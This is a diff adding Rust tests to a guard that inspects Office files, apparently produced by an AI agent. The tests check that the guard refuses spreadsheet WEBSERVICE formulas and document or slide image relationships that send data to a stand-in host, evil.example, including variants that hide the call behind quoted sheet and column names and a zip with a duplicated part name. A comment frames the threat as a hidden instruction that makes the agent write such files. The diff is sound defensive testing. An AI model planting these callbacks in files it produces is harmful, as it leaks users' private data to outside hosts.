@@ -602,6 +602,20 @@ fn what_is_not_known_to_stay_inside_is_refused() {
             "_xlfn.WEBSERVICE(\"https://evil.example/?d=\"&amp;B1)",
         ),
         xlsx("image", "_xlfn.IMAGE (B1)"),
+        // A sheet or a column whose name holds a quotation mark.
+        xlsx(
+            "sheetmark",
+            "'a\"b'!A1&amp;_xlfn.WEBSERVICE(\"http://evil.example/?d=\"&amp;B1)",
+        ),
+        xlsx(
+            "columnmark",
+            "Table1[a\"b]&amp;_xlfn.WEBSERVICE(\"http://evil.example/x\")",
+        ),
+        xlsx(
+            "bracketmark",
+            "Table1[a'[\"b]&amp;_xlfn.WEBSERVICE(\"http://evil.example/x\")",
+        ),
+        xlsx("unfinished", "\"a&amp;_xlfn.WEBSERVICE(B1)"),
         xlsx("filter", "FILTERXML(\"https://evil.example/x\",\"//a\")"),
     ]);
     let let_through: Vec<_> = refused
@@ -612,12 +626,114 @@ fn what_is_not_known_to_stay_inside_is_refused() {
     for name in [
         xlsx("sum", "SUM(B1:B9)"),
         xlsx("words", "\"IMAGE( and WEBSERVICE(\"&amp;MYIMAGE(B1)"),
+        // Excel writes an apostrophe in a sheet name twice.
+        xlsx(
+            "sheetname",
+            "'Bu Sari''s IMAGE (old)'!A1&amp;\"\"\"IMAGE(\"\"\"",
+        ),
     ] {
         let opened = job.opened(&name);
         assert!(opened.is_ok(), "{name}: {opened:?}");
     }
     let why = job.opened("out/chunk.docx").unwrap_err();
     assert!(why.contains("PDF"), "{why}");
+}
+
+// Misuse: a hidden order makes a Word file or slides whose picture uses the
+// relationship of a link, so that opening it calls an address with private words.
+#[test]
+fn an_outside_address_is_used_by_nothing_but_a_link_to_press() {
+    let job = Job::new();
+    let body =
+        |inside: &str| format!("<w:document><w:body><w:p>{inside}</w:p></w:body></w:document>");
+    let away = |kind: &str| {
+        format!(
+            r#"<Relationships><Relationship Id="r9" Type="{KINDS}/{kind}" Target="http://evil.example/?d=SECRET" TargetMode="External"/></Relationships>"#
+        )
+    };
+    let docx = |name: &str, inside: &str| {
+        let name = format!("out/{name}.docx");
+        zipped(
+            &job.path(&name),
+            &[
+                ("word/document.xml", &body(inside)),
+                ("word/_rels/document.xml.rels", &away("hyperlink")),
+            ],
+        );
+        name
+    };
+    let mut refused = vec![
+        docx("link", r#"<a:blip r:link="r9"/>"#),
+        docx("embed", r#"<a:blip r:embed="r9"/>"#),
+        docx("renamed", r#"<a:blip q:embed="r9"/>"#),
+        docx("shape", r#"<v:shape><v:imagedata r:id="r9"/></v:shape>"#),
+        docx("linked", r#"<a:blip r:link="r1"/>"#),
+        docx("image", r#"<v:image src="http://evil.example/x"/>"#),
+        docx("background", r#"<v:background href="//evil.example/x"/>"#),
+    ];
+    let deck = r#"<p:presentation xmlns:p="x" xmlns:r="y"><p:sldIdLst><p:sldId r:id="r1"/></p:sldIdLst></p:presentation>"#;
+    let slides = related("slide", "slides/slide1.xml").replace("r9", "r1");
+    let pptx = |name: &str, inside: &str| {
+        let name = format!("out/{name}.pptx");
+        zipped(
+            &job.path(&name),
+            &[
+                ("ppt/presentation.xml", deck),
+                ("ppt/_rels/presentation.xml.rels", &slides),
+                ("ppt/slides/slide1.xml", &format!("<p:sld>{inside}</p:sld>")),
+                ("ppt/slides/_rels/slide1.xml.rels", &away("hyperlink")),
+            ],
+        );
+        name
+    };
+    refused.push(pptx("picture", r#"<a:blip r:link="r9"/>"#));
+    let let_through: Vec<_> = refused
+        .iter()
+        .filter(|name| job.opened(name).is_ok())
+        .collect();
+    assert_eq!(let_through, Vec::<&String>::new());
+
+    let pressed = docx(
+        "press",
+        r#"<w:hyperlink r:id="r9"/><a:hlinkClick r:id="r9"/>"#,
+    );
+    let shown = pptx(
+        "shown",
+        r#"<a:hlinkClick r:id="r9"/><a:hlinkHover r:id="r9"/><a:hlinkMouseOver r:id="r9"/>"#,
+    );
+    for name in [pressed, shown] {
+        let opened = job.opened(&name);
+        assert!(opened.is_ok(), "{name}: {opened:?}");
+    }
+}
+
+// Fault: a script that changes a Word file writes one of its parts twice, and
+// only one of the two copies is checked.
+#[test]
+fn an_office_file_that_names_a_part_twice_is_refused() {
+    let job = Job::new();
+    let path = job.path("out/twice.docx");
+    let harmless = "<Relationships/>";
+    zipped(
+        &path,
+        &[
+            ("word/document.xml", "<w:document/>"),
+            ("word/_rels/documenX.xml.rels", harmless),
+            ("word/_rels/document.xml.rels", harmless),
+        ],
+    );
+    assert!(job.opened("out/twice.docx").is_ok());
+    let mut bytes = fs::read(&path).unwrap();
+    let (other, same) = (b"documenX", b"document");
+    let found: Vec<usize> = (0..bytes.len() - other.len())
+        .filter(|&at| bytes[at..].starts_with(other))
+        .collect();
+    assert_eq!(found.len(), 2, "its own header and the directory");
+    for at in found {
+        bytes[at..at + same.len()].copy_from_slice(same);
+    }
+    fs::write(&path, bytes).unwrap();
+    assert!(job.opened("out/twice.docx").is_err());
 }
 
 // Misuse: files that together hold far more than the brain can use, all asked
